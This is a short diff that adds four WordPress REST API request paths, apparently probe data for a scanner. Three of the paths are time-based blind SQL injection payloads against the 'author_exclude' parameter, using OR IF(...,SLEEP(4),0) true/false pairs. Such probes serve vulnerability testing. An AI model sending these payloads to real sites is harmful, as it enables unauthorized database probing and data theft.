@@ -1,0 +1,4 @@
+i_base	/wp/v2/posts/999999?author_exclude=0
+i_par	/wp/v2/posts/999999?author_exclude=0)
+i_true	/wp/v2/posts/999999?author_exclude=0)%20OR%20IF(1=1,SLEEP(4),0)--%20-
+i_false	/wp/v2/posts/999999?author_exclude=0)%20OR%20IF(1=2,SLEEP(4),0)--%20-
